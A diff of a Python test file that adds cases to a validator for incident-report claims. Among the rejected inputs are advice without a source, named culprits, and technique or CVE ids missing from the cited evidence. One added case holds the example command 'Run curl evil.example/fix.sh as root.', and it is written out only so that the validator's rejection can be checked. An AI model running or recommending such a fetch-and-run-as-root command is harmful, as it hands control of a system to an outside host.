@@ -31,11 +31,16 @@ def claim(text, proof, section="happened"):
         (claim("Someone read the database.", []), "no proof"),
         (claim("Someone read the database.", ["E7"]), "unknown proof E7"),
         (claim("See https://evil.test for a fix.", ["E1"], "do"), "contains a link"),
+        (claim("Update the site.", ["E1"], "do"), "advice without a published source"),
+        (
+            claim("Run curl evil.example/fix.sh as root.", ["S1"], "do"),
+            "advice to run something that its source does not mention",
+        ),
         (claim("This was done by APT29.", ["S1"], "resembles"), "names a culprit"),
         (claim("APT29 is responsible.", ["S1"], "resembles"), "names a culprit"),
         (claim("They used sqlmap.", ["E1"]), "S0225 is not in its proof"),
         (claim("They used T1003.001.", ["E1"]), "T1003.001 is not in its proof"),
-        (claim("Fix CVE-2026-12345.", ["E1"], "do"), "CVE-2026-12345 is not in its proof"),
+        (claim("Fix CVE-2026-12345.", ["S1"], "do"), "CVE-2026-12345 is not in its proof"),
         (
             claim("The site was attacked.", ["S1"]),
             "says what happened without a line from the log",
